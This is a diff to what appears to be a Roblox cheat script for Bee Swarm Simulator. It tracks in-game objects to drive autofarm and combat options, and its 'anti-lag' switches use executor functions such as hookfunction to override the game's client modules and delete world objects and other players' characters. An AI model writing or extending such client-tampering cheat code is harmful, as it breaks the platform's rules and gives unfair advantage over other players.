+					tracked.mondo = nil
+				end
+			else
+				tracked[bossKey][child] = nil
+			end
+		end))
+
+		for _, child in ipairs(workspace.Monsters:GetChildren()) do
+			local name = child.Name
+			local bossKey = bossMobKeys[name]
+
+			if not bossKey then
+				if name ~= "Mondo Chick (Lvl 8)" then
+					local matched = nil
+
+					for k, mobTable in pairs(mobTrackers) do
+						UIPadding2 = k
+
+						if string.find(name, UIPadding2, 1, true) then
+							mobTable[child] = true
+							matched = true
+							break
+						end
+					end
+
+					if not matched then
+						tracked.mobs[child] = true
+					end
+				else
+					tracked.mondo = child
+				end
+			else
+				tracked[bossKey][child] = true
+			end
+		end
+	end
+
+	connections:Add("particles", workspace.Particles.ChildAdded:Connect(function(n)
+		local L = n.Name
+
+		if L == "WarningDisk" then
+			if cfg.autofarm.farmmeteorshowers and RunService.Heartbeat:Wait() and n.BrickColor.Name == "Royal purple" then
+				tracked.meteors[n] = true
+			end
+
+			if n.Size.X < 10 and cfg.autofarm.farmshowers then
+				tracked.showers[n] = os.time()
+			elseif n.Size.X > 38 then
+				tracked.crabcoconuts[n] = os.time()
+
+				if state.coconuts then
+					state.coconuts += 1
+				end
+			elseif n.Size.X > 20 and n.Size.X < 40 and (cfg.autofarm.farmcoconuts or cfg.autofarm.farmcombococonuts or cfg.convert.coconut) then
+				if n:FindFirstChild("GuiAttach") then
+					tracked.combococonuts[n] = true
+				else
+					tracked.coconuts[n] = os.time()
+					local P
+
+					P = n.ChildAdded:Connect(function(l)
+						if l.Name == "GuiAttach" then
+							tracked.coconuts[n] = nil
+							tracked.combococonuts[n] = true
+							P:Disconnect()
+						end
+					end)
+
+					task.wait(0.25)
+
+					if P then
+						P:Disconnect()
+					end
+				end
+			elseif n.Size.X == 10 and cfg.combat.killvicious then
+				tracked.avoid[n] = 8
+			end
+		elseif L == "AreaRing" and cfg.autofarm.farmmarks then
+			tracked.marks[n] = true
+		elseif L == "Bubble" and (cfg.autofarm.farmbubbles or cfg.autofarm.autopopstar or cfg.face.bubbles or cfg.face.gbubbles) then
+			tracked.bubbles[n] = true
+		elseif L == "Crosshair" and not state.precise and (cfg.autofarm.farmprecise or cfg.autofarm.farmprecisemark or cfg.convert.standInPrecise) then
+			tracked.precise[n] = true
+		elseif L == "DustBunnyInstance" and cfg.autofarm.farmfuzzbombs then
+			tracked.fuzzbombs[n] = true
+		elseif L == "Guiding Star" and cfg.autofarm.autoguidingstar then
+			tracked.guiding[n] = true
+		elseif L == "Grenade" and (cfg.combat.killcommando or cfg.combat.commandohelp) then
+			tracked.grenades[n] = true
+		elseif L == "Triangle" and cfg.autofarm.farmtriangulate then
+			tracked.triangulate[n] = true
+		elseif L == "Spinner" and cfg.stickbug.enabled then
+			if n:FindFirstChild("Part") then
+				tracked.avoid[n.Part] = 20
+			else
+				local P
+
+				P = n.ChildAdded:Connect(function(l)
+					if l.Name == "Part" then
+						tracked.avoid[n.Part] = 20
+						P:Disconnect()
+					end
+				end)
+
+				task.wait(0.25)
+
+				if P then
+					P:Disconnect()
+				end
+			end
+		elseif L == "StickBugTotem" and cfg.stickbug.enabled then
+			tracked.totems[n] = true
+		elseif L == "PollenHealthBar" and cfg.stickbug.enabled then
+			tracked.stickbugtext[n] = true
+		elseif (L == "Gust" or L == "TornadoInstance") and cfg.combat.killwindy then
+			tracked.avoid[n] = 22
+		elseif L == "PetalPart" and (cfg.autofarm.farmpetals or cfg.autoquest.blooms) then
+			tracked.petals[n] = true
+		end
+	end))
+
+	connections:Add("particles2", workspace.Particles.ChildRemoved:Connect(function(n)
+		local H = n.Name
+
+		if H == "WarningDisk" then
+			if n.BrickColor.Name == "Royal purple" then
+				tracked.meteors[n] = nil
+			end
+
+			if n.Size.X < 10 then
+				tracked.showers[n] = nil
+			elseif n.Size.X > 38 then
+				tracked.crabcoconuts[n] = nil
+			elseif n.Size.X > 20 and n.Size.X < 40 then
+				tracked.combococonuts[n] = nil
+				tracked.coconuts[n] = nil
+			elseif n.Size.X == 10 then
+				task.wait(2)
+
+				if tracked then
+					tracked.avoid[n] = nil
+				end
+			end
+		elseif H == "AreaRing" then
+			tracked.marks[n] = nil
+		elseif H == "Bubble" then
+			tracked.bubbles[n] = nil
+		elseif H == "Crosshair" and not state.precise then
+			tracked.precise[n] = nil
+		elseif H == "DustBunnyInstance" then
+			tracked.fuzzbombs[n] = nil
+		elseif H == "Guiding Star" then
+			tracked.guiding[n] = nil
+		elseif H == "Grenade" then
+			tracked.grenades[n] = nil
+		elseif H == "Triangle" then
+			tracked.triangulate[n] = nil
+		elseif H == "Spinner" then
+			tracked.avoid[n.Part] = nil
+		elseif H == "StickBugTotem" then
+			tracked.totems[n] = nil
+		elseif H == "PollenHealthBar" then
+			tracked.stickbugtext[n] = nil
+		elseif H == "Gust" or H == "TornadoInstance" then
+			tracked.avoid[n] = nil
+		elseif H == "PetalPart" then
+			tracked.petals[n] = nil
+		end
+	end))
+
+	watchBalloons = function(enable)
+		if not enable or connections:Get("balloons") then
+			if not enable and not cfg.autofarm.farmballoons2 and not cfg.face.balloons and not cfg.face.gballoons then
+				connections:Cancel("balloons")
+				connections:Cancel("balloons2")
+			end
+		else
+			local FieldBalloons = workspace.Balloons:FindFirstChild("FieldBalloons")
+			if not FieldBalloons then
+				return
+			end
+
+			connections:Add("balloons", FieldBalloons.ChildAdded:Connect(function(child)
+				tracked.balloons[child] = true
+			end))
+
+			connections:Add("balloons2", FieldBalloons.ChildRemoved:Connect(function(child)
+				tracked.balloons[child] = nil
+			end))
+
+			for _, child in ipairs(FieldBalloons:GetChildren()) do
+				tracked.balloons[child] = true
+			end
+		end
+	end
+
+	watchClouds = function(enable)
+		if not enable or connections:Get("clouds") then
+			if not enable and not cfg.combat.killwindy and not cfg.autofarm.farmclouds then
+				connections:Cancel("clouds")
+				connections:Cancel("clouds2")
+			end
+		else
+			connections:Add("clouds", workspace.Clouds.ChildAdded:Connect(function(child)
+				tracked.clouds[child] = true
+			end))
+
+			connections:Add("clouds2", workspace.Clouds.ChildRemoved:Connect(function(child)
+				tracked.clouds[child] = nil
+			end))
+
+			for _, child in ipairs(workspace.Clouds:GetChildren()) do
+				tracked.clouds[child] = true
+			end
+		end
+	end
+
+	watchDupedTokens = function(enable)
+		if not enable or connections:Get("dupedtokens") then
+			if not enable and not cfg.autoquest.dupedtokens and not cfg.autofarm.farmdupedtokens then
+				connections:Cancel("dupedtokens")
+				connections:Cancel("dupedtokens2")
+			end
+		else
+			local DupedTokens = workspace.Camera:FindFirstChild("DupedTokens")
+			if not DupedTokens then
+				return
+			end
+
+			connections:Add("dupedtokens", DupedTokens.ChildAdded:Connect(function(child)
+				local FrontDecal = child:FindFirstChild("FrontDecal")
+
+				if not FrontDecal or not (FrontDecal.Texture == "rbxassetid://1472425802" or FrontDecal.Texture == "rbxassetid://1472580249" or FrontDecal.Texture == "rbxassetid://1472532912" or FrontDecal.Texture == "rbxassetid://2032949183" or FrontDecal.Texture == "rbxassetid://1472491940" or FrontDecal.Texture == "rbxassetid://1489734171" or FrontDecal.Texture == "rbxassetid://1837410537") then
+					if not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=5877939956" then
+						tracked.dupedtokens[child] = { decal = FrontDecal, time = os.clock() }
+					else
+						tracked.dupedsmiley[child] = os.clock()
+					end
+				else
+					tracked.dupedbear[child] = os.clock()
+				end
+			end))
+
+			connections:Add("dupedtokens2", DupedTokens.ChildRemoved:Connect(function(child)
+				tracked.dupedbear[child] = nil
+				tracked.dupedsmiley[child] = nil
+				tracked.dupedtokens[child] = nil
+			end))
+		end
+	end
+
+	watchStations = function(enable)
+		if not enable or connections:Get("stations") then
+			if not enable and not cfg.autofarm.farmprecise and not cfg.autofarm.farmprecisemark and not cfg.convert.standInPrecise then
+				connections:Cancel("stations")
+				connections:Cancel("stations2")
+			end
+		else
+			local Stations = workspace:FindFirstChild("Stations")
+			if not Stations then
+				return
+			end
+
+			connections:Add("stations", Stations.ChildAdded:Connect(function(child)
+				local Sign = child:FindFirstChild("Sign")
+
+				if not Sign then
+					local connection = nil
+
+					connection = child.ChildAdded:Connect(function(child2)
+						if child2.Name == "Sign" then
+							local FrontDecal = child2:FindFirstChild("FrontDecal")
+
+							if not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749" then
+								local connection2 = nil
+
+								connection2 = child2.ChildAdded:Connect(function(child3)
+									if child3.Name == "FrontDecal" then
+										if child3.Texture == "http://www.roblox.com/asset/?id=8173559749" then
+											tracked.precisemark[child] = true
+										end
+
+										connection2:Disconnect()
+									end
+								end)
+							else
+								tracked.precisemark[child] = true
+							end
+
+							connection:Disconnect()
+						end
+					end)
+				else
+					local FrontDecal = Sign:FindFirstChild("FrontDecal")
+
+					if not (not FrontDecal or FrontDecal.Texture ~= "http://www.roblox.com/asset/?id=8173559749") then
+						tracked.precisemark[child] = true
+					end
+				end
+			end))
+
+			connections:Add("stations2", Stations.ChildRemoved:Connect(function(child)
+				tracked.precisemark[child] = nil
+			end))
+		end
+	end
+
+	watchAlerts = function(enable)
+		if not (not enable or connections:Get("alert")) then
+			connections:Add("flames", workspace.PlayerFlames.ChildAdded:Connect(function(child)
+				tracked.flames[child] = os.clock()
+			end))
+
+			connections:Add("flames2", workspace.PlayerFlames.ChildRemoved:Connect(function(child)
+				tracked.flames[child] = nil
+			end))
+		end
+	end
+
+	watchFlowers = function(enable)
+		if not enable or connections:Get("flowers") then
+			if not enable and not cfg.autofarm.farmleaves and not cfg.autoquest.ants then
+				connections:Cancel("flowers")
+				connections:Cancel("flowers2")
+			end
+		else
+			local Flowers = workspace:FindFirstChild("Flowers")
+			if not Flowers then
+				return
+			end
+
+			connections:Add("flowers", Flowers.DescendantAdded:Connect(function(descendant)
+				if descendant.Name == "LeafBurst" or descendant.Name == "Sparkles" then
+					tracked.leaves[descendant.Parent] = true
+				elseif descendant.Name == "FireParticles" then
+					tracked.antfire[descendant.Parent] = true
+				end
+			end))
+
+			connections:Add("flowers2", Flowers.DescendantRemoving:Connect(function(descendant)
+				if descendant.Name == "LeafBurst" or descendant.Name == "Sparkles" then
+					tracked.leaves[descendant.Parent] = nil
+				elseif descendant.Name == "FireParticles" then
+					tracked.antfire[descendant.Parent] = nil
+				end
+			end))
+		end
+	end
+
+	watchBlooms = function(enable)
+		if not enable or connections:Get("blooms") then
+			if not enable and not cfg.autofarm.farmblooms and not cfg.face.blooms then
+				connections:Cancel("blooms")
+				connections:Cancel("blooms2")
+			end
+		else
+			connections:Add("blooms", workspace.Happenings.PoppablePlants.ChildAdded:Connect(function(child)
+				tracked.blooms[child] = true
+			end))
+
+			connections:Add("blooms2", workspace.Happenings.PoppablePlants.ChildRemoved:Connect(function(child)
+				tracked.blooms[child] = nil
+			end))
+		end
+	end
+
+	watchNpcBees = function(enable)
+		if not enable or connections:Get("npcbees") then
+			if not enable and not cfg.combat.killwindy and not cfg.autofarm.farmfireflies then
+				connections:Cancel("npcbees")
+				connections:Cancel("npcbees2")
+			end
+		else
+			connections:Add("npcbees", workspace.NPCBees.ChildAdded:Connect(function(child)
+				if child.Name ~= "Windy" or not cfg.combat.killwindy then
+					if not (child.Name ~= "Firefly" or not cfg.autofarm.farmfireflies) then
+						tracked.fireflies[child] = true
+					end
+				else
+					tracked.windy[child] = true
+				end
+			end))
+
+			connections:Add("npcbees2", workspace.NPCBees.ChildRemoved:Connect(function(child)
+				if child.Name ~= "Windy" or not cfg.combat.killwindy then
+					if not (child.Name ~= "Firefly" or not cfg.autofarm.farmfireflies) then
+						tracked.fireflies[child] = nil
+					end
+				else
+					tracked.windy[child] = nil
+				end
+			end))
+
+			for _, child in ipairs(workspace.NPCBees:GetChildren()) do
+				if child.Name ~= "Windy" or not cfg.combat.killwindy then
+					if not (child.Name ~= "Firefly" or not cfg.autofarm.farmfireflies) then
+						tracked.fireflies[child] = true
+					end
+				else
+					tracked.windy[child] = true
+				end
+			end
+		end
+	end
+
+	watchRbcMobs = function(enable)
+		if not enable or connections:Get("rbcmobs") then
+			if not enable and not cfg.rbc.enabled and not cfg.beesmas.roboparty then
+				connections:Cancel("rbcmobs")
+				connections:Cancel("rbcmobs2")
+			end
+		else
+			local mobKeys = {
+				["Gold Cogmower"] = "goldcogs",
+				Cogturret = "cogturrets",
+				["Party Mechsquito"] = "partymech",
+				["Party Cogmower"] = "partycog",
+				["Party Cogturret"] = "partycogturret",
+				["Party Mega Mechsquito"] = "partymegamech",
+				["Mega Mechsquito"] = "megamech",
+				Mechsquito = "mech",
+				Cogmower = "cogs",
+			}
+
+			connections:Add("rbcmobs", workspace.ChildAdded:Connect(function(n)
+				local l = mobKeys[n.Name]
+
+				if l then
+					tracked[l][n] = true
+				end
+			end))
+
+			connections:Add("rbcmobs2", workspace.ChildRemoved:Connect(function(n)
+				local l = mobKeys[n.Name]
+
+				if l then
+					tracked[l][n] = nil
+				end
+			end))
+
+			for _, child in ipairs(workspace:GetChildren()) do
+				local mobKey = mobKeys[child.Name]
+
+				if mobKey then
+					tracked[mobKey][child] = true
+				end
+			end
+		end
+	end
+end
+
+local switches, order = {}, {}
+local antiLagFolder = {}
+function antiLagFolder.AddSwitch(label, fn, _, key)
+	key = key or "main"
+	switches[key] = fn
+	order[#order + 1] = { key = key, label = label }
+	return { Set = function(v) fn(v) end }
+end
+local function installSwitches()
+				antiLagFolder.AddSwitch("Hide Tokens", function(n)
+					if n then
+						local n, p = pcall(function()
+							local u = require(ReplicatedStorage.CollectiblesAnimator)
+
+							if not isfunctionhooked(u.Spawn) then
+								local P
+
+								P = hookfunction(u.Spawn, function(...)
+									if not ... or not tracked then
+										return P(...)
+									else
+										tokenFilter.TokenSpawn(...)
+									end
+								end)
+
+								hookfunction(u.AnimateCollect, function()
+								end)
+
+								hookfunction(u.Destroy, function()
+								end)
+
+								hookfunction(u.Update, function()
+								end)
+
+								tokenFilter.list[u.AnimateCollect] = true
+								tokenFilter.list[u.Destroy] = true
+								tokenFilter.list[u.Update] = true
+								tokenFilter.list[u.Spawn] = true
+								local P = workspace:FindFirstChild("Collectibles")
+
+								if P then
+									P:Destroy()
+									tracked.tokenlink = {}
+									tracked.tokens = {}
+								end
+							end
+						end)
+
+						if not n then
+							ui.Notify("Hide Tokens", "Failed to hook function:\n" .. tostring(p))
+						end
+					end
+				end, "antilag", "tokens", { Hook = true })
+
+				antiLagFolder.AddSwitch("Hide Particles", function(n)
+					if n then
+						local n, p = pcall(function()
+							local o = require(ReplicatedStorage.LocalAmulets).CreatePlayerAmulets
+
+							if not isfunctionhooked(o) then
+								hookfunction(o, function()
+								end)
+
+								tokenFilter.list[o] = true
+							end
+
+							local o = require(ReplicatedStorage.LocalFX).ClientRun
+
+							if not isfunctionhooked(o) then
+								local l
+
+								l = hookfunction(o, function(...)
+									local G = { ... }
+									local u, y = G[1], G[2]
+									if not u or not y or not tracked or tokenFilter:LocalFX(u, y) then
+										return l(...)
+									end
+								end)
+
+								tokenFilter.list[o] = true
+								state.precise = true
+							end
+						end)
+
+						if not n then
+							ui.Notify("Hide Particles", "Failed to hook function:\n" .. tostring(p))
+						end
+					end
+				end, "antilag", "particles", { Hook = true })
+
+				antiLagFolder.AddSwitch("Hide Precise Targets", function(n)
+					if n then
+						local n, p = pcall(function()
+							local O = require(ReplicatedStorage.LocalFX).ClientRun
+
+							if not isfunctionhooked(O) then
+								local P
+
+								P = hookfunction(O, function(...)
+									local H = { ... }
+									local G, L = H[1], H[2]
+									if not G or not L or not tracked or tokenFilter:LocalFX(G, L) then
+										return P(...)
+									end
+								end)
+
+								tokenFilter.list[O] = true
+								state.precise = true
+							end
+						end)
+
+						if not n then
+							ui.Notify("Hide Precise Targets", "Failed to hook function:\n" .. tostring(p))
+						end
+					end
+				end, "antilag", "precise", { Hook = true })
+
+				antiLagFolder.AddSwitch("Hide Duped Tokens", function(n)
+					if n then
+						local n, p = pcall(function()
+							local y = require(ReplicatedStorage.DupedTokensAnimator)
+
+							if not isfunctionhooked(y.Spawn) then
+								local P
+
+								P = hookfunction(y.Spawn, function(H)
+									if not H or not tracked then
+										return P(H)
+									else
+										tokenFilter:DupedTokenSpawn(H)
+									end
+								end)
+
+								tokenFilter.list[y.Spawn] = true
+								local P
+
+								P = hookfunction(y.Destroy, function(H, Z)
+									if not H or not tracked then
+										return P(H, Z)
+									else
+										tokenFilter.DupedTokenDestroy(H)
+									end
+								end)
+
+								tokenFilter.list[y.Destroy] = true
+								local P
+
+								P = hookfunction(y.Charge, function(H)
+									if not H or not tracked then
+										return P(H)
+									else
+										tokenFilter.DupedTokenCharge(H)
+									end
+								end)
+
+								tokenFilter.list[y.Charge] = true
+								local P
+
+								P = hookfunction(y.Uncharge, function(O)
+									if not O or not tracked then
+										return P(O)
+									else
+										tokenFilter.DupedTokenUncharge(O)
+									end
+								end)
+
+								tokenFilter.list[y.Uncharge] = true
+								local P = workspace.Camera:FindFirstChild("DupedTokens")
+
+								if P then
+									P:Destroy()
+									tracked.dupedbear = {}
+									tracked.dupedsmiley = {}
+									tracked.dupedtokens = {}
+								end
+							end
+						end)
+
+						if not n then
+							ui.Notify("Hide Duped Tokens", "Failed to hook function:\n" .. tostring(p))
+						end
+					end
+				end, "antilag", "dupedtokens", { Hook = true })
+
+				antiLagFolder.AddSwitch("Hide Marks", function(n)
+					if n then
+						local n, p = pcall(function()
+							local L = require(ReplicatedStorage.ClientScripts.Listeners.StationsListener).Actions
+
+							if not isfunctionhooked(L.Spawn) then
+								local l
+
+								l = hookfunction(L.Spawn, function(u)
+									if tracked then
+										tokenFilter.StationSpawn(u)
+									else
+										return l(l)
+									end
+								end)
+
+								local l
+
+								l = hookfunction(L.AnimDestroy, function(u)
+									if tracked then
+										tracked.precisemark[u.Id] = nil
+										tracked.marks[u.Id] = nil
+									else
+										return l(l)
+									end
+								end)
+
+								tokenFilter.list[L.AnimDestroy] = true
+								tokenFilter.list[L.Spawn] = true
+								local l = workspace:FindFirstChild("Stations")
+
+								if l then
+									l:Destroy()
+									tracked.precisemark = {}
+									tracked.marks = {}
+								end
+							end
+						end)
+
+						if not n then
+							ui.Notify("Hide Marks", "Failed to hook function:\n" .. tostring(p))
+						end
+					end
+				end, "antilag", "stations", { Hook = true })
+
+				antiLagFolder.AddSwitch("Hide Bees", function(n)
+					if n and not connections:Get("bees") then
+						for n, n in ipairs(workspace.Bees:GetChildren()) do
+							n:Destroy()
+						end
+
+						connections:Add("bees", workspace.Bees.ChildAdded:Connect(function(n)
+							RunService.Heartbeat:Wait()
+							n:Destroy()
+						end))
+					end
+				end, "antilag", "bees")
+
+				antiLagFolder.AddSwitch("Hide Flowers", function(n)
+					if n then
+						local n = workspace:FindFirstChild("Flowers")
+
+						if n then
+							n:Destroy()
+						end
+					end
+				end, "antilag", "flowers")
+
+				antiLagFolder.AddSwitch("Destroy Balloons", function(n)
+					if n then
+						local n = workspace.Balloons:FindFirstChild("FieldBalloons")
+
+						if n then
+							n:Destroy()
+						end
+
+						tracked.balloons = {}
+					end
+				end, "antilag", "balloons")
+
+				local destroyTexturesSwitch = antiLagFolder.AddSwitch("Destroy Textures", function(n)
+					if not n then
+						cfg.antilag.textures = n
+						saveConfig()
+					else
+						local L = workspace.Toys["Sticker Printer"].StickerPrinterModel
+						local y = workspace.Toys["Sticker Stack"].StackModel
+						local o = workspace:FindFirstChild("Collectibles")
+						local Z = workspace.Particles
+
+						for p, p in ipairs(workspace:GetDescendants()) do
+							local P = p.ClassName
+
+							if P == "BasePart" or P == "Part" or P == "WedgePart" or P == "TrussPart" or P == "UnionOperation" or P == "SpawnLocation" then
+								if p.CollisionGroup == "BoostBallBarrier" then
+									p:Destroy()
+								else
+									p.Material = Enum.Material.Plastic
+									p.Reflectance = 0
+								end
+							elseif (P == "Decal" or P == "Texture") and p.Texture ~= "rbxassetid://3581259086" and not p:IsDescendantOf(L) and not p:IsDescendantOf(y) and (not state.hive or not p:IsDescendantOf(state.hive)) and (not o or not p:IsDescendantOf(o)) and not p:IsDescendantOf(Z) then
+								p:Destroy()
+							elseif P == "ParticleEmitter" and p.Name ~= "PuffshroomSpores" and not p:IsDescendantOf(Z) then
+								p:Destroy()
+							end
+						end
+
+						cfg.antilag.textures = n
+						saveConfig()
+					end
+				end)
+
+				antiLagFolder.AddSwitch("Destroy Decorations", function(n)
+					if n then
+						local n = workspace:FindFirstChild("Amulets")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Shell Amulets")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Stickbug Amulets")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("BallArrowFolder")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("BoostBalls")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Campsite")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("ClassicMinigame")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Cubs")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Faces")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("FieldDecos")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Frame")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Frogs")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Goo")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Paths")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Invisible Walls")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Leaderboards")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Territories")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("TheGamesEvent")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("TheGames_WideBanners")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Bee Bear Hive")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Noob Bear")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("OnettNPC")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Pro Bear")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Top Bear")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("BuckoAtHQ")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("RileyAtHQ")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Honey")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Lion")
+
+						if n then
+							n:Destroy()
+						end
+
+						local n = workspace:FindFirstChild("Map")
+
+						if n then
+							local L = n:FindFirstChild("Fences")
+
+							if L then
+								n.Fences:Destroy()
+							end
+						end
+
+						local n = workspace:FindFirstChild("HiveDeco")
+
+						if n then
+							local L = n:FindFirstChild("HiveModels")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("StickerCanvases")
+
+							if L then
+								L:Destroy()
+							end
+						end
+
+						local n = workspace:FindFirstChild("HivePlatforms")
+
+						if n then
+							for L, L in ipairs(n:GetChildren()) do
+								for n, n in ipairs(L:GetChildren()) do
+									if n.Name == "Platform" then
+										n.CanCollide = false
+									elseif n.Name ~= "Hive" and n.Name ~= "PlayerRef" then
+										n:Destroy()
+									end
+								end
+							end
+						end
+
+						local n = workspace:FindFirstChild("Decorations")
+
+						if n then
+							local L = n:FindFirstChild("Misc")
+
+							if L then
+								for y, y in ipairs(L:GetChildren()) do
+									if string.find(y.Name, "Blue Flower") or y.Name == "Bamboo" or y.Name == "Bush" or y.Name == "Mushroom" then
+										y:Destroy()
+									end
+								end
+							end
+
+							local L = n:FindFirstChild("35ZoneCave")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("BubbleWandChimney")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("TreatBooth")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("Coconut Field")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("Pepper Patch")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("Pine Tree")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("SpiderCave")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("Petal Shop")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("JumpGames")
+
+							if L then
+								L:Destroy()
+							end
+
+							local L = n:FindFirstChild("PEggMaze")
+
+							if L then
+								L:Destroy()
+							end
+
+							for L, L in ipairs(n:GetChildren()) do
+								if string.find(L.Name, "Dandelion") or string.find(L.Name, "Clover") or string.find(L.Name, "Rose") or string.find(L.Name, "Sign") or string.find(L.Name, "Glider") or L.Name == "ShopWord" then
+									L:Destroy()
+								end
+							end
+						end
+
+						for n, n in ipairs(workspace:GetChildren()) do
+							if n.ClassName == "Part" and n.CollisionGroup == "BoostBallBarrier" then
+								n:Destroy()
+							end
+						end
+
+						for n, n in ipairs(removelinks) do
+							pathNodes[n] = nil
+							pathLinks[n] = nil
+
+							for O, O in pairs(pathLinks) do
+								O[n] = nil
+							end
+						end
+					end
+				end, "antilag", "decorations")
+
+				destroyTexturesSwitch.Set(cfg.antilag.textures)
+
+				antiLagFolder.AddSwitch("Disable 3D Rendering", function(n)
+					RunService:Set3dRenderingEnabled(not n)
+
+					if n then
+						local n = Instance.new("Frame")
+						n.Size = UDim2.new(1, 0, 1, 0)
+						n.BackgroundColor3 = Color3.new(0, 0, 0)
+						n.BorderSizePixel = 0
+						n.ZIndex = 0
+						n.Parent = ScreenGui
+					else
+						local n = ScreenGui:FindFirstChild("Frame")
+
+						if n then
+							n:Destroy()
+						end
+					end
+				end, "antilag", "norender")
+
+				antiLagFolder.AddSwitch("Hide Other Players", function(n)
+					if n and not connections:Get("antilagplayers") then
+						for n, n in game.Players:GetPlayers() do
+							if n ~= localPlayer then
+								n.Character:Destroy()
+							end
+						end
+
+						connections:Add("antilagplayers", game.Players.PlayerAdded:Connect(function(n)
+							if n ~= localPlayer then
+								threadCount += 1
+
+								connections:Add(threadCount, n.CharacterAdded:Connect(function(n)
+									n:Destroy()
+								end))
+							end
+						end))
+					end
+				end, "antilag", "players")
+
+				antiLagFolder.AddSwitch("Hide BSS UI", function(n)
+					localPlayer.PlayerGui.ScreenGui.Enabled = not n
+				end, "antilag", "bssui")
+
+				antiLagFolder.AddSwitch("Anti Lag", function(enabled)
+					if not (not enabled or connections:Get("antilag")) then
+						settings().Rendering.QualityLevel = "Level01"
+						workspace.Terrain.WaterWaveSize = 0
+						workspace.Terrain.WaterWaveSpeed = 0
+						workspace.Terrain.WaterReflectance = 0
+						workspace.Terrain.WaterTransparency = 0
+						Lighting.GlobalShadows = false
+						Lighting.FogEnd = math.huge
+						Lighting.FogStart = math.huge
+						Lighting.Brightness = 0
+
+						connections:Add("antilag", Lighting.Changed:Connect(function()
+							Lighting.GlobalShadows = false
+							Lighting.FogEnd = math.huge
+							Lighting.FogStart = math.huge
+							Lighting.Brightness = 0
+						end))
+
+						gameApi:Event("PlayerSettingsEvent", "PollenPopUps", false)
+					end
+				end, "antilag", "main")
+end
+local api = { switches = order }
+local legacy = { hidetokens = "tokens", hideeffects = "particles", hidebees = "bees", hidescenery = "flowers", hideballoons = "balloons", destroytextures = "textures", destroydecor = "decorations", hide3d = "norender", hideactors = "players", hidegameui = "bssui", antialag = "main" }
+api.legacy = legacy
+function api.get(key) return Config.niroXAntilag[key] == true end
+function api.set(key, v)
+	key = legacy[key] or key
+	Config.niroXAntilag[key] = v == true
+	Config.perf = type(Config.perf) == "table" and Config.perf or {}
+	for oldName, newName in pairs(legacy) do
+		if newName == key then Config.perf[oldName] = v == true end
+	end
+	saveConfig()
+	local fn = switches[key]
+	if fn then
+		local ok, err = pcall(fn, v == true)
+		if not ok then Logger.warn("[Performance] " .. tostring(key) .. ": " .. tostring(err)) end
+	end
+end
+function api.tracked() return tracked end
+function api.start()
+	installSwitches()
+	local ok, err = pcall(startTracking)
+	if not ok then Logger.warn("[Detect] " .. tostring(err)) end
+	for _, s in ipairs(order) do
+		if Config.niroXAntilag[s.key] then api.set(s.key, true) end
+	end
+end
+function api.stop()
+	for name in pairs(connections.list) do connections:Remove(name) end
+	pcall(function() RunService:Set3dRenderingEnabled(true) end)
+	tracked = nil
+end
+return api
+end)()
 
 NiroTrack.spawn(function()
 	task.wait(2.5)
-	if Runtime.alive then
-		local e = niroEngine()
-		if e and type(e.start) == "function" then pcall(e.start) end
-	end
+	if Runtime.alive then NiroX.start() end
 end)
 
 Game.tokenIcons = {}
@@ -2175,33 +6734,39 @@ local function pruneArray(arr, key)
 	end
 end
 
